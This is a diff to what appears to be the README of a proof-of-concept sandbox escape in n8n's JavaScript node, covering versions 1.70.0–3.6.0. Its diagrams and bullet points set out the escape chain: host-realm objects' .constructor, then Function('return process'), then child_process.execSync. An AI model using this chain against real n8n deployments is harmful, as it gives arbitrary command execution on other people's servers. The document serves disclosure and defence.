@@ -6,23 +6,27 @@ Proof-of-concept exploit for a sandbox escape vulnerability in n8n's JavaScript 
 
 Affected: n8n 1.70.0 – 3.6.0  
 
-How It Works
-Sandbox (node:vm)          Host Realm
-┌──────────────────┐       ┌──────────────────┐
-│  require          │──────▶│  Function (host)  │
-│  .constructor     │       │  .call('return   │
-│                   │       │   process')()     │
-│                   │       │       │           │
-│                   │       │       ▼           │
-│                   │       │  process          │
-│                   │       │  .mainModule      │
-│                   │       │  .require('child_ │
-│                   │       │   process')       │
-│                   │       │  .execSync('id')  │
-└──────────────────┘       └──────────────────┘
+The Escape
+  Sandbox (node:vm)                    Host Realm
+  ┌─────────────────────┐              ┌─────────────────────┐
+  │                     │  .constructor │                     │
+  │  require ───────────┼─────────────▶│  Function (host)    │
+  │  Buffer  ───────────┼─────────────▶│                     │
+  │  setTimeout ────────┼─────────────▶│  ('return process') │
+  │  TextDecoder ───────┼─────────────▶│        │            │
+  │  ... 14 objects     │              │        ▼            │
+  │                     │              │  process.mainModule │
+  │  ❌ frozen Function │              │  .require('child_   │
+  │  ❌ frozen Object   │              │   process')         │
+  │  ❌ no eval         │              │  .execSync('whoami')│
+  │  ❌ no __proto__    │              │        │            │
+  │                     │              │        ▼            │
+  │  "Hardened sandbox" │              │  💀 Game Over       │
+  └─────────────────────┘              └─────────────────────┘
+Why it works:
 
-
-require, Buffer, setTimeout etc. are injected as host-realm objects
-.constructor on any of them returns the host Function (not the frozen sandbox copy)
-Function('return process')() runs in the host realm → returns real process
-process.mainModule.require('child_process').execSync() → arbitrary command
+n8n injects 14+ host-realm objects into the sandbox (require, Buffer, setTimeout...)
+.constructor on any of them → host-realm Function (not the frozen sandbox copy)
+Function('return process')() compiles and runs in the host realm
+process.mainModule.require('child_process') bypasses the allowlist entirely
+Every "protection" in the sandbox is irrelevant — they all guard the wrong realm
